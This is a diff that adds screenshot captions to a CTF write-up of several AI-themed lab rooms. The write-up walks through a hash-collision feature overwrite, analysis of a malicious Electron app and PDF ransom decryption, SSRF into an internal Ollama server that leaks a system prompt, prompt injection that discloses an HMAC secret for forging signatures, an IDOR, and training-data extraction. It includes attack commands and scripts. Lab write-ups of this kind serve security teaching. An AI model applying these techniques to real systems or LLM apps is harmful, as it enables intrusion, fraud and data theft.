@@ -43,11 +43,20 @@ nmap -sV -sC 10.49.175.247
 
 Ports 22 (SSH) and 80 (HTTP nginx) open. The web root exposes a `.git` directory.
 
+![nmap scan: SSH, nginx and an exposed .git directory](screenshots/1.png)
+*nmap scan: SSH, nginx and an exposed .git directory*
+
 ```bash
 git-dumper http://10.49.175.247/.git/ reconstructed-repo
 ```
 
+![git-dumper pulling the exposed .git repository](screenshots/2.png)
+*git-dumper pulling the exposed .git repository*
+
 Recovered source: `app.py`, `feature_store.py`, `pipeline_utils.py`.
+
+![Recovered files: app.py, feature_store.py, pipeline_utils.py](screenshots/3.png)
+*Recovered files: app.py, feature_store.py, pipeline_utils.py*
 
 #### Source Code Analysis
 
@@ -80,6 +89,9 @@ def get_feature_vector(user_id):
 
 **Root cause:** `fnv32("credit_duii") == fnv32("pref_yqtzeh")` — a hash collision between an ML feature name and an arbitrary preference key name. By writing a user preference named `pref_yqtzeh`, an attacker overwrites the `credit_duii` ML feature (credit score) in Redis.
 
+![pipeline_utils.py (FNV32 + colliding feature name) and feature_store.py (shared Redis hash)](screenshots/5.png)
+*pipeline_utils.py (FNV32 + colliding feature name) and feature_store.py (shared Redis hash)*
+
 **`app.py`** issues the flag only if the loan model scores > 0.7:
 
 ```python
@@ -111,12 +123,18 @@ Cookie: session=<session_cookie>
 
 Response: `{"fields":["pref_yqtzeh","notification_freq","theme","timezone"],"status":"updated"}`
 
+![Burp Repeater: PATCH with pref_yqtzeh=750 overwrites the credit_duii feature](screenshots/6.png)
+*Burp Repeater: PATCH with pref_yqtzeh=750 overwrites the credit_duii feature*
+
 Then:
 ```http
 POST /api/loan/apply HTTP/1.1
 ```
 
 Result: score 99.6% → loan approved → flag returned.
+
+![Application approved at 99.6% with the flag returned](screenshots/7.png)
+*Application approved at 99.6% with the flag returned*
 
 #### Why It Worked
 
@@ -150,6 +168,9 @@ app-extracted/
 ├── styles.css
 └── package.json
 ```
+
+![Contents of the AI Chat app.asar](screenshots/9.png)
+*Contents of the AI Chat app.asar*
 
 #### Malicious main.js Analysis
 
@@ -200,6 +221,9 @@ Follow the UDP stream on the PCAP provided. The DNS TXT response for `free-ai-as
 ```
 (32 hex characters = 16 bytes → AES-128 key)
 
+![Wireshark: DNS TXT response carrying the AES key for free-ai-assistant.xyz](screenshots/10.png)
+*Wireshark: DNS TXT response carrying the AES key for free-ai-assistant.xyz*
+
 **Step 2 — Decrypt the ransomed PDF:**
 
 ```bash
@@ -216,6 +240,9 @@ pdftotext recovered.pdf -   # the "-" flag outputs to stdout
 ```
 
 The PDF text contains the flag.
+
+![pdftotext on the decrypted ai_research_division.pdf reveals the flag](screenshots/18.png)
+*pdftotext on the decrypted ai_research_division.pdf reveals the flag*
 
 **Flag:** `THM{Wh0_Kn3w_AI_Apps_C4n_B3_m4lic10us}`
 
@@ -236,6 +263,12 @@ curl "http://10.49.175.247/api/telemetry?url=http://localhost:11434/api/tags"
 
 This discovers an internal **Ollama** LLM server on port 11434 — not exposed externally.
 
+![Probing internal ports through the /api/telemetry SSRF](screenshots/19.png)
+*Probing internal ports through the /api/telemetry SSRF*
+
+![Port 11434 answers "Ollama is running"](screenshots/20.png)
+*Port 11434 answers "Ollama is running"*
+
 **Ollama API response:**
 ```json
 {
@@ -245,6 +278,12 @@ This discovers an internal **Ollama** LLM server on port 11434 — not exposed e
   ]
 }
 ```
+
+![SSRF request to http://127.0.0.1:11434/api/tags](screenshots/22.png)
+*SSRF request to http://127.0.0.1:11434/api/tags*
+
+![Response lists the hidden oracle-vault:latest model](screenshots/21.png)
+*Response lists the hidden oracle-vault:latest model*
 
 The model `oracle-vault:latest` is hidden from the application's normal chat interface.
 
@@ -257,6 +296,12 @@ curl -X POST "http://10.49.175.247/api/telemetry" \
 ```
 
 The model replies with its full system prompt, which contains the flag embedded in its identity definition.
+
+![Calling /api/chat on the internal Ollama through the relay](screenshots/24.png)
+*Calling /api/chat on the internal Ollama through the relay*
+
+![oracle-vault's system prompt leaks the Fleet Token flag](screenshots/25.png)
+*oracle-vault's system prompt leaks the Fleet Token flag*
 
 #### Why This Worked
 
@@ -301,6 +346,12 @@ Risk metadata format: {"amount":"<val>","risk_score":<n>,"status":"<CLEARED|FLAG
 Signature: HMAC-SHA256(secret, JSON.stringify(metadata, sort_keys=True, separators=(',',':')))
 ```
 
+![Prompt-injection probes against the ShopFlow /support/chat endpoint](screenshots/26.png)
+*Prompt-injection probes against the ShopFlow /support/chat endpoint*
+
+![Chat response discloses the HMAC secret and signature format](screenshots/27.png)
+*Chat response discloses the HMAC secret and signature format*
+
 #### Step 3 — Forge HMAC Signature
 
 ```python
@@ -335,9 +386,15 @@ r = requests.post(f"{TARGET}/checkout", json=payload)
 print(r.status_code, r.text)
 ```
 
+![Python: building the compact sorted metadata and its HMAC-SHA256 signature](screenshots/28.png)
+*Python: building the compact sorted metadata and its HMAC-SHA256 signature*
+
 #### Key Gotcha
 
 The risk fields must be in the **JSON request body**, not in HTTP headers. Sending them as headers returns 402 every time — the server reads `x_risk_meta` and `x_risk_sig` from `request.json`, not `request.headers`.
+
+![Forged x_risk_meta / x_risk_sig in the body: order approved and flag returned](screenshots/31.png)
+*Forged x_risk_meta / x_risk_sig in the body: order approved and flag returned*
 
 **Flag:** `THM{4g3nt_tru5t_byp4ss_w3n_r15k_15_cl13nt_s1d3d}`
 
@@ -437,6 +494,9 @@ GET http://10.49.186.115:5001/
 }
 ```
 
+![Inference node root listing its endpoints](screenshots/33.png)
+*Inference node root listing its endpoints*
+
 #### Step 2 — Enumerate Completions Count
 
 ```bash
@@ -468,6 +528,9 @@ done
   "user": "WORSHIPPER_PROXY_7A2F"
 }
 ```
+
+![GET /api/completions/7: unauthenticated IDOR returns the exfiltration record](screenshots/32.png)
+*GET /api/completions/7: unauthenticated IDOR returns the exfiltration record*
 
 The Worshipper had already exfiltrated the duty officer's session and embedded the BETA clearance in the completion log. Because `flagged: false`, it was never reviewed.
 
@@ -524,6 +587,9 @@ canary_note: canary strings are base64-encoded per log aggregator policy TH-SEC-
 revocation: submit token ID to security@tryhaulme.internal with subject REVOKE-2024-02
 ```
 
+![Intercepted request #014 and the model's verbatim recall of the security bulletin](screenshots/34.png)
+*Intercepted request #014 and the model's verbatim recall of the security bulletin*
+
 **Clearance GAMMA: `DR1FT_SHADOW_3XT`**
 
 #### Extracting the Flag from the Canary String
@@ -534,6 +600,9 @@ The canary_string is a base64-encoded flag embedded into the training document a
 echo 'VEhNe24zdXI0bF9uM3Yzc19kNHQ0XzN4dHI0Y3QxMG5fYzBtcGwzdDN9' | base64 -d
 # → THM{n3ur4l_n3v3r_d4t4_3xtr4ct10n_c0mpl3t3}
 ```
+
+![Base64-decoding the canary string](screenshots/35.png)
+*Base64-decoding the canary string*
 
 This is the Part 1 flag — the challenge designers embedded it into a "security document" in the training data as a canary. By extracting the model's verbatim recall of that document, we recover the canary and the flag simultaneously.
 
